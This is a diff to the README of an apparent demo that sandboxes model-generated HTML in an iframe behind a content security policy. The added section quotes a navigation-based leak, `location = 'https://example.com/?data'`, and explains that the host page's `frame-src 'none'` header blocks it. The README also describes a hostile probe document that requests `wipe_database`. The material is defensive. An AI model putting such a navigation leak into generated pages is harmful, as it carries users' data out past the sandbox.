@@ -28,7 +28,7 @@ The server does not try to clean the HTML. The containment is the sandbox, not a
 
 ```bash
 python demo.py            # offline; writes ../../runs/02_ag_ui/open_ended/
-python -m pytest -q       # 5 offline tests (2 need the browser)
+python -m pytest -q       # 6 offline tests (3 need the browser)
 ```
 
 Saved output: the calculator shows `$10.00` for 4 cups, computed inside the frame, and its Order button returns as an allowed action. A hostile document reports `parent.document: blocked`, `localStorage: blocked`, `network: blocked`, then asks for `wipe_database` and gets `RUN_ERROR` with 0 model calls. Screenshots: `screenshot.png`, `screenshot_probe.png`.
@@ -36,6 +36,10 @@ Saved output: the calculator shows `$10.00` for 4 cups, computed inside the fram
 ## Why the policy goes first
 
 The hostile document puts its script **before** `<head>`. A policy inserted "inside head" would arrive after that script had already run. `inject_csp` therefore writes `<!doctype html><meta ...>` first and the model's markup after it.
+
+## Blocking navigation takes the host page
+
+The iframe cannot stop itself from navigating: `location = 'https://example.com/?data'` would carry data out even though the frame's policy says no network. The **host page** blocks that with `frame-src 'none'` (`HOST_PAGE_CSP` in `shared/sandbox/sandbox.py`), sent as a response header. Embed the frame in a page without that policy and the leak is open.
 
 ## What the sandbox does not protect against
 
